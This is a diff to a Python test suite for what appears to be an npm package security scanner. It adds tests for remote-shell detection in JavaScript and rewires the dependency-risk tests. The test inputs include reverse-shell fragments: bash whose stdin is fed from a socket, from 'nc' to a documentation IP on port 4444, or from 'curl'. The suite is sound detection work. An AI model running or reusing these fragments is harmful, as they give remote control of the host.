@@ -22,8 +22,9 @@ from boomstack.features.py_ast import analyse_python
 from boomstack.features.schema import Capability
 from boomstack.features.scripts import analyse_scripts
 from boomstack.models import Severity
+from boomstack.plugins.base import run_plugins
 from boomstack.plugins.builtin.code_behaviour import CodeBehaviourPlugin
-from boomstack.plugins.builtin.install_hooks import InstallHooksPlugin
+from boomstack.plugins.builtin.dependency_risk import DependencyRiskPlugin
 from tests.fixtures.build_fixtures import Member, make_tgz, manifest
 from tests.unit.test_plugins import context, signals
 
@@ -293,6 +294,54 @@ def test_a_shell_that_is_connected_to_a_socket():
         assert Capability.REMOTE_SHELL not in found_in_js(socket_shell(**part))
 
 
+PIPES = 'const net = require("net"), cp = require("child_process"); const sh = cp.spawn("bash");\n'
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "a.stdout.pipe(sh.stdin);",
+        "a.stderr.pipe(sh.stdin);",
+        "a['stdout'].pipe(sh.stdin);",
+        "function f(a) { const from = a.process?.stdout; if (from) from.pipe(sh.stdin); }",
+        "const from = a.stdout;\nlog('stdout');\nfrom.pipe(sh.stdin);",
+        "throw new Error(`no stdout: ${text}`); a.stdout.pipe(sh.stdin);",
+        "const [stdout, stderr] = texts; a.stdout.pipe(sh.stdin);",
+        "const { stdout } = await run(); a.stdout.pipe(sh.stdin);",
+    ],
+)
+def test_the_output_of_a_program_is_no_socket(source):
+    assert Capability.REMOTE_SHELL not in found_in_js(PIPES + source)
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "client.pipe(sh.stdin);",
+        "stdout.pipe(sh.stdin);",
+        "const stdout = client; stdout.pipe(sh.stdin);",
+        "const from = client; from.pipe(sh.stdin);",
+        "const from = client; const other = a.stdout; from.pipe(sh.stdin);",
+        "function f(stdout) { const from = stdout; from.pipe(sh.stdin); }",
+        "let from = a.stdout; from = client; from.pipe(sh.stdin);",
+        "const from = a.stdout; { const from = client; from.pipe(sh.stdin); }",
+        "function f(from) { from.pipe(sh.stdin); } const from = a.stdout; f(client);",
+        "const a = {}; a.stdout = client; a.stdout.pipe(sh.stdin);",
+        "const a = {}; a['stdout'] = client; a.stdout.pipe(sh.stdin);",
+        "const a = { stdout: client }; a.stdout.pipe(sh.stdin);",
+        "const a = { 'stdout': client }; const from = a.stdout; from.pipe(sh.stdin);",
+        "const a = { stdout: $ }; a.stdout.pipe(sh.stdin);",
+        "const a = { ['stdout']: client }; a.stdout.pipe(sh.stdin);",
+        "const a = cp.spawn('nc', ['192.0.2.1', '4444']); a.stdout.pipe(sh.stdin);",
+        "const a = cp.spawn('/usr/bin/openssl', args); a.stdout.pipe(sh.stdin);",
+        "const a = cp.exec('curl 192.0.2.1'); a.stdout.pipe(sh.stdin);",
+        "a.stdout.pipe(sh.stdin); client.pipe(sh.stdin);",
+    ],
+)
+def test_what_only_looks_like_the_output_of_a_program(source):
+    assert Capability.REMOTE_SHELL in found_in_js(PIPES + source)
+
+
 # Findings
 
 
@@ -322,9 +371,13 @@ def test_findings(config, source, signal):
 # Dependencies
 
 
+def about_dependencies(ctx):
+    return signals(run_plugins([DependencyRiskPlugin()], ctx).findings)
+
+
 def dependency(config, address, section="dependencies"):
     ctx = npm(config, **{section: {"left": "^1.0.0", "right": address}})
-    found = signals(InstallHooksPlugin().analyse(ctx))
+    found = about_dependencies(ctx)
     return found.get("deps.remote_address") or found.get("deps.repository_address")
 
 
@@ -403,14 +456,14 @@ def test_an_address_in_an_odd_spelling(config, address):
 
 def test_many_repositories_do_not_hide_a_web_address(config):
     wanted = {f"r{n}": "github:a/b" for n in range(500)} | {"last": "https://example.org/x.tgz"}
-    found = signals(InstallHooksPlugin().analyse(npm(config, dependencies=wanted)))
+    found = about_dependencies(npm(config, dependencies=wanted))
     assert {"deps.remote_address", "deps.repository_address"} <= set(found)
 
 
 def test_a_bundled_package_can_ask_for_an_address_too(config):
     inner = manifest("inner", dependencies={"x": "https://example.org/x.tgz"})
     ctx = npm(config, Member("package/node_modules/inner/package.json", inner))
-    found = signals(InstallHooksPlugin().analyse(ctx))["deps.remote_address"]
+    found = about_dependencies(ctx)["deps.remote_address"]
     assert found.evidence[0].location.startswith("package/node_modules/inner/package.json")
 
 
